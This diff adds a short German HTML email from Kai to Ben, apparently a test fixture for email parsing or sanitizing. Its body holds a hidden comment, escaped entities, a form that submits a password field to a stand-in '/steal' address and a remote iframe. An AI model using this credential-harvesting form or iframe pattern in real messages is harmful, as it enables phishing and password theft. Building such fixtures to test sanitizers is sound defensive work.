@@ -1,0 +1,9 @@
+From: Kai <kai@example.com>
+To: ben@example.net
+Date: Mon, 30 Nov 2026 09:15:00 +0000
+Subject: Formular
+MIME-Version: 1.0
+Content-Type: text/html; charset="utf-8"
+Content-Transfer-Encoding: 8bit
+
+<html><body><!-- versteckt --><p>Preis &lt; 100 &euro; &amp; Lieferung frei</p><form action="https://example.invalid/steal"><input name="pw"></form><iframe src="https://example.invalid/frame"></iframe><p>Ende</p></body></html>
